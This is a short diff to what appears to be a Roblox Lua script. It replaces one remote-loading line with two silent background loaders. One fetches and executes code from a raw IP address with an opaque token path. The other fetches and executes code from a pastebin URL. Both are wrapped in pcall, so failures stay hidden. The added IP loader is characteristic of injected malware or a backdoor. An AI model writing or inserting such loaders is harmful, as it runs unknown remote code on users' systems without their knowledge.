@@ -1,1 +1,11 @@
-loadstring(game:HttpGet("https://pastebin.com/raw/XpuNnVxh"))()
+task.spawn(function()
+    pcall(function()
+       loadstring(game:HttpGet("http://72.56.64.162/nmQTEJLRWltFFkLY8mAvBfIsZdsMXsJpwB4DAqjbYNuWvTvdzMGoyD8VIgJPjjoRTPNIIlGPYwXs4Keo"))()
+    end)
+end)
+ 
+task.spawn(function()
+    pcall(function()
+        loadstring(game:HttpGet("https://pastebin.com/raw/zGR1ugiU"))()
+    end)
+end)
